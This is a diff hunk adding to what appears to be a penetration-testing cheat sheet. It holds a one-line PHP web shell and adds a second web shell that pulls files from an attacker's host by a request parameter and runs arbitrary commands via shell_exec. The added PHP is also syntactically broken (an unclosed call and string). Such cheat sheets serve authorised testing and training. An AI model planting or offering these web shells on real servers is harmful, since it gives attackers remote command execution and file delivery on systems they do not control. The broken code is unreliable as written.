@@ -86,6 +86,17 @@ From within vi -> :!bash
 __PHP Web Shell__
 ```php
 <?php echo shell_exec($_GET['cmd']); ?>
+
+# Windows version (first part is for file upload)
+<?php
+if (isset($_REQUEST['fupload'])) {
+   file_put_contents($_REQUEST['fupload'], file_get_contents("http://[My IP address]:[Port where files will be hosted]/" . $_REQUEST['fupload']
+};
+# RCE
+if (isset($_REQUEST['fexec'])) {
+   echo "<pre>" . shell_exec($_REQUEST['fexec']) . "</pre>;
+};
+?>
 ```
 
 __Reverse Shells__
